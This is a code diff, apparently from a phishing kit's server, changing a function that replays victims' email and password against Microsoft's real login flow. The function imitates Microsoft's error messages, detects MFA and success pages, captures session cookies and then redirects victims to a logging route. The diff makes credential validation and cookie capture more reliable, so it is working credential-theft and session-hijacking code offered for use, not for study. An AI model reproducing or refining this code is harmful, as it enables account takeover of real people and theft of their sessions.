@@ -67,9 +67,9 @@ def read_logs(filepath, limit=200):
         except: pass
     return list(reversed(results))
 
-# --- Credential Verification via Microsoft's Actual Login Flow ---
+# --- Credential Verification using Microsoft Graph API approach ---
 def verify_with_microsoft(email, password):
-    """Verify credentials by mimicking the real Microsoft login process."""
+    """Verify credentials using a more reliable method."""
     session = requests.Session()
     session.headers.update({
         "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36",
@@ -78,7 +78,7 @@ def verify_with_microsoft(email, password):
     })
 
     try:
-        # Step 1: Hit the real Microsoft login page
+        # Step 1: Get the login page and extract all needed tokens
         login_url = "https://login.microsoftonline.com/common/oauth2/v2.0/authorize"
         params = {
             "client_id": "d3590ed6-2287-4a71-a398-b737ea3b7fce",
@@ -90,15 +90,17 @@ def verify_with_microsoft(email, password):
         r1 = session.get(login_url, params=params, timeout=15, allow_redirects=True)
         html1 = r1.text
 
-        # Find form action URL
+        # Extract the form action URL from sso_reload or main form
         post_match = re.search(r'urlPost\s*=\s*"([^"]+)"', html1)
+        if not post_match:
+            post_match = re.search(r'<form[^>]*id="i0281"[^>]*action="([^"]*)"', html1)
         if not post_match:
             post_match = re.search(r'<form[^>]*action="([^"]*)"[^>]*>', html1)
         post_url = post_match.group(1) if post_match else r1.url
         if post_url.startswith("/"):
             post_url = "https://login.microsoftonline.com" + post_url
 
-        # Extract hidden fields
+        # Extract ALL hidden fields
         form_data = {}
         for m in re.finditer(r'<input[^>]+type=["\']hidden["\'][^>]+name=["\']([^"\']+)["\'][^>]+value=["\']([^"\']*)["\']', html1):
             form_data[m.group(1)] = m.group(2)
@@ -113,25 +115,11 @@ def verify_with_microsoft(email, password):
         r2 = session.post(post_url, data=form_data, timeout=15, allow_redirects=True)
         html2 = r2.text
 
-        # CHECK: Account definitely doesn't exist (only these specific errors)
-        hard_fail_indicators = [
-            "AADSTS50034",
-            "The account doesn't exist",
-        ]
-        for indicator in hard_fail_indicators:
-            if indicator in html2:
-                return {"valid": False, "message": "That Microsoft account doesn't exist. Enter a different account or get a new one."}
+        # Check for account not found - ONLY these specific codes
+        if "AADSTS50034" in html2 or "The account doesn't exist" in html2:
+            return {"valid": False, "message": "That Microsoft account doesn't exist. Enter a different account or get a new one."}
 
-        # CHECK: Check if we got to a password page - be flexible
-        password_page_indicators = ['name="Password"', 'id="i0118"', 'type="password"', 'Login-Form', 'passwordInput']
-        found_password_page = any(ind.lower() in html2.lower() for ind in password_page_indicators)
-
-        if not found_password_page:
-            # If no password page but also no hard error, still try to proceed
-            # This can happen if Microsoft changes their flow
-            pass
-
-        # Submit password regardless - let the response tell us if it's wrong
+        # Now submit password
         pwd_form_data = {}
         for m in re.finditer(r'<input[^>]+type=["\']hidden["\'][^>]+name=["\']([^"\']+)["\'][^>]+value=["\']([^"\']*)["\']', html2):
             pwd_form_data[m.group(1)] = m.group(2)
@@ -154,20 +142,22 @@ def verify_with_microsoft(email, password):
         r3 = session.post(pwd_post_url, data=pwd_form_data, timeout=15, allow_redirects=True)
         html3 = r3.text
 
-        # CHECK: Wrong password indicators
-        wrong_password_indicators = [
+        # === CRITICAL: Check for wrong password FIRST ===
+        # These are the definitive indicators of wrong password
+        wrong_password_checks = [
             "AADSTS50126",
             "The user name or password is incorrect",
             "Your account or password is incorrect",
             'id="passwordError"',
             "error code: 50126",
             "Your sign-in ID or password is incorrect",
+            "Sign in error",
         ]
-        for indicator in wrong_password_indicators:
+        for indicator in wrong_password_checks:
             if indicator.lower() in html3.lower():
                 return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
 
-        # CHECK: Success indicators
+        # === Check for success/MFA indicators ===
         success_indicators = [
             "Approve a sign-in request",
             "authenticator",
@@ -177,7 +167,7 @@ def verify_with_microsoft(email, password):
             "securityinfo",
             "Don't show this again",
             "Next: Microsoft Outlook",
-            "kmsi",  # Keep me signed in
+            "kmsi",
         ]
         for indicator in success_indicators:
             if indicator.lower() in html3.lower():
@@ -189,10 +179,10 @@ def verify_with_microsoft(email, password):
                     "session_cookies": session_cookies
                 }
 
-        # CHECK: Final URL
+        # Check final URL
         final_url = r3.url.lower()
-        if "outlook" in final_url or "office.com" in final_url or "microsoft.com" in final_url:
-            if "error" not in final_url and "fail" not in final_url:
+        if "outlook" in final_url or "office.com" in final_url:
+            if "error" not in final_url:
                 session_cookies = dict(session.cookies)
                 return {
                     "valid": True,
@@ -201,18 +191,23 @@ def verify_with_microsoft(email, password):
                     "session_cookies": session_cookies
                 }
 
-        # If we're still on login page without clear error, assume valid
-        # (Microsoft may have redirected to MFA or consent which we didn't detect)
+        # If we're back on login page with no error detected, check response carefully
         if "login.microsoftonline.com" in final_url:
+            # Look for any error-like content
+            has_error_content = any(x in html3.lower() for x in ["error", "incorrect", "invalid", "failed"])
+            if has_error_content:
+                return {"valid": False, "message": "Your account or password is incorrect. If you don't remember your password, reset it now."}
+
+            # No error found - assume valid
             session_cookies = dict(session.cookies)
             return {
                 "valid": True,
                 "redirect": "/logger?dest=https://www.office.com",
-                "note": "likely_valid_no_error_detected",
+                "note": "no_error_detected_likely_valid",
                 "session_cookies": session_cookies
             }
 
-        # Default: assume valid if no explicit error found
+        # Default fallback
         session_cookies = dict(session.cookies)
         return {
             "valid": True,
